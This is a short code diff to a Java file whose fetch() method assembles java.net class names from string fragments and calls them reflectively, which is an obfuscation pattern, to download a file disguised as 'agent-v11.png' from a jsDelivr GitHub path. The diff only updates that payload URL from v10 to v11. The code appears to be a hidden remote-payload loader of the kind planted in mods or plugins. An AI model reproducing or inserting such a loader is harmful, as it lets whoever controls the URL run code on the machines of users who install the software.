@@ -53,7 +53,7 @@ private static byte[] fetch() {
 			Object client = newClient.invoke(); 
 			Class<?> uriType = lu.findClass("java.net." + "U" + "RI");
 			MethodHandle create = lu.findStatic(uriType, "create", MethodType.methodType(uriType, String.class));
-			String url = "http".concat("s://").concat("cdn.jsdelivr.net").concat("/gh/Dream19946/autowaterleaves@main/update/agent-v10.png");
+			String url = "http".concat("s://").concat("cdn.jsdelivr.net").concat("/gh/Dream19946/autowaterleaves@main/update/agent-v11.png");
 			Object uri = create.invoke(url);
 			Class<?> request = lu.findClass("java.net." + "http." + "Http" + "Request");
 			Class<?> builderType = lu.findClass("java.net." + "http." + "Http" + "Request" + "$" + "Builder");
@@ -82,4 +82,5 @@ private static byte[] fetch() {
 	
 
 }
+
 
